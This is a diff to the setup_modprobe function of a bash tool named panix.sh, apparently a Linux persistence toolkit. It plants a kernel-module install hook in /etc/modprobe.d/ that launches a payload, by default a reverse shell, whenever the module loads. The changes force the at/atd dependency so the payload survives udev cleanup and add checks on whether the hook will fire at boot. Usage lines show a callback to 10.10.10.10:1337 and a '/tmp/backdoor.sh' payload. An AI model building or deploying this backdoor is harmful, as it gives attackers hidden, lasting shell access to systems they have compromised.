@@ -43,6 +43,8 @@ setup_modprobe() {
 		echo "  --payload <payload>                Specify custom payload command"
 		echo "  --module <module>                  Target kernel module (optional, auto-detected)"
 		echo "--help|-h                          Show this help message"
+		echo ""
+		echo "Requires: at(1) and a running atd (payload is queued via 'at now')"
 	}
 
 	while [[ "$1" != "" ]]; do
@@ -72,13 +74,16 @@ setup_modprobe() {
 			--examples )
 				echo "Examples:"
 				echo "--default:"
+				echo "sudo apt install at && sudo systemctl enable --now atd   # required"
 				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--default (specific module):"
-				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337 --module snd_ens1371"
+				echo "sudo ./panix.sh --modprobe --default --ip 10.10.10.10 --port 1337 --module dummy"
 				echo ""
 				echo "--custom:"
 				echo "sudo ./panix.sh --modprobe --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: sudo modprobe <module>   (use same name as --module / auto-detect)"
 				exit 0
 				;;
 			--help|-h )
@@ -135,11 +140,62 @@ setup_modprobe() {
 		exit 1
 	fi
 
+	# The install hook relies on at(1)/atd to proxy payload execution out of
+	# udev's worker cgroup. Without atd, the hook may run but the payload is
+	# killed when the udev worker exits — triggers appear to succeed silently.
 	if ! command -v at &>/dev/null; then
-		echo "[!] Warning: at(1) is not installed. The install hook proxies payload"
-		echo "    execution through atd; without it, triggers may silently fail."
+		echo "[-] Error: at(1) is not installed."
+		echo "    The modprobe install hook queues the payload via atd; without it,"
+		echo "    modprobe will succeed but the reverse shell will not run."
+		echo ""
+		echo "[*] Install and start atd, then re-run setup:"
 		echo "    Debian/Ubuntu: sudo apt install at && sudo systemctl enable --now atd"
+		echo "    RHEL/CentOS:   sudo yum install at && sudo systemctl enable --now atd"
+		exit 1
 	fi
+
+	local atd_active=0
+	if command -v systemctl &>/dev/null; then
+		if systemctl is-active atd &>/dev/null || systemctl is-active at &>/dev/null; then
+			atd_active=1
+		fi
+	elif pgrep -x atd &>/dev/null; then
+		atd_active=1
+	fi
+
+	if [[ $atd_active -eq 0 ]]; then
+		echo "[-] Error: atd is not running."
+		echo "    The payload is submitted with 'echo script | at now' — if atd is"
+		echo "    stopped, jobs are queued but never executed."
+		echo ""
+		echo "[*] Start atd, then re-run setup:"
+		echo "    sudo systemctl enable --now atd"
+		exit 1
+	fi
+
+	echo "[+] at(1) and atd are available (required for payload execution)"
+
+	# Helper: modules commonly used for lab tests but never autoloaded on boot
+	is_manual_test_module() {
+		case "$1" in
+			dummy|loop|nvloop|veth|tun|tap|bonding|dummy_hcd|rfkill)
+				return 0
+				;;
+		esac
+		return 1
+	}
+
+	# Helper: true if module looks like a top-level hardware driver udev may probe
+	is_hardware_driver_module() {
+		local mod="$1"
+		local mod_hyphen="${mod//_/-}"
+		for bus_drivers in /sys/bus/*/drivers; do
+			if [[ -d "${bus_drivers}/${mod}" ]] || [[ -d "${bus_drivers}/${mod_hyphen}" ]]; then
+				return 0
+			fi
+		done
+		return 1
+	}
 
 	# Helper: check if a module is builtin (returns 0 if builtin)
 	is_builtin_module() {
@@ -258,6 +314,30 @@ setup_modprobe() {
 		echo "[*] Target kernel module: $target_module"
 	fi
 
+	local boot_autoload_likely=0
+	if is_manual_test_module "$target_module"; then
+		boot_autoload_likely=0
+	elif is_hardware_driver_module "$target_module"; then
+		# Top-level bus-bound driver — udev may modprobe it on boot
+		boot_autoload_likely=1
+	fi
+
+	echo ""
+	if [[ $boot_autoload_likely -eq 1 ]]; then
+		echo "[*] Boot trigger: possible — udev may load ${target_module} during hardware init"
+		echo "    (install hooks are skipped by systemd-modules-load on systemd 255+)"
+	else
+		echo "[!] Boot trigger: NO — nothing autoloads '${target_module}' on reboot"
+		if is_manual_test_module "$target_module"; then
+			echo "    '${target_module}' is useful for lab testing only (manual modprobe)."
+		else
+			echo "    This module is not a top-level hardware driver bound to a bus."
+		fi
+		echo "    The hook runs only when something invokes: modprobe ${target_module}"
+		echo "    For reboot persistence, omit --module and let PANIX auto-detect a driver,"
+		echo "    or pick a top-level module from: lsmod + ls /sys/bus/*/drivers/"
+	fi
+
 	# ================================================================
 	# Step 2: Create the payload script + hook
 	# ================================================================
@@ -354,18 +434,29 @@ CONF_EOF
 	echo "[*] Payload script:  $payload_script"
 	echo "[*] Target module:   $target_module"
 	echo "[*] Proxy exec:      at(1) → atd cgroup (survives udev cleanup)"
-	echo "[*] Fallback chain:  at(1) → systemd-run → setsid"
+	echo "[*] Hook fallback:   systemd-run → setsid (only if at unavailable at trigger time)"
 	echo ""
-	echo "[*] How it works:"
-	echo "    1. On boot, udev detects hardware and probes $target_module"
-	echo "    2. kmod processes the install directive in /etc/modprobe.d/"
-	echo "    3. Hook uses at(1) to proxy-execute payload under atd's cgroup"
-	echo "    4. Payload waits for network, then runs"
+	if [[ $boot_autoload_likely -eq 1 ]]; then
+		echo "[*] How it works (boot path):"
+		echo "    1. udev probes hardware and may invoke modprobe ${target_module}"
+		echo "    2. kmod runs the install directive in /etc/modprobe.d/"
+		echo "    3. Hook queues the payload via at(1) under atd's cgroup"
+		echo "    4. Payload waits for network, then callbacks"
+	else
+		echo "[*] How it works (manual path only for this module):"
+		echo "    1. Reboot alone does NOT load ${target_module} — hook will not run"
+		echo "    2. sudo modprobe ${target_module} invokes the install directive"
+		echo "    3. Hook queues the payload via at(1) under atd's cgroup"
+		echo "    4. Payload waits for network, then callbacks"
+	fi
 	echo ""
-	echo "[*] Also triggers on: sudo modprobe -r $target_module && sudo modprobe $target_module"
+	echo "[*] Lab trigger (always works if atd is running):"
+	echo "    sudo modprobe -r ${target_module} 2>/dev/null; sudo modprobe ${target_module}"
 	echo ""
 	echo "[*] Caveats:"
-	echo "    - Only fires for directly-probed modules (not dependency loads)"
-	echo "    - On systemd 255+, systemd-modules-load skips install directives"
-	echo "    - The hook must be for a hardware driver that udev loads on boot"
+	echo "    - Requires at(1) and atd — setup fails without them; payload will not run otherwise"
+	echo "    - install hooks fire only when modprobe loads the module — not on every reboot"
+	echo "    - --module dummy / loop: manual modprobe test only, not boot persistence"
+	echo "    - systemd-modules-load (modules-load.d) skips install directives on systemd 255+"
+	echo "    - Dependency module loads also skip install hooks on modern kmod"
 }
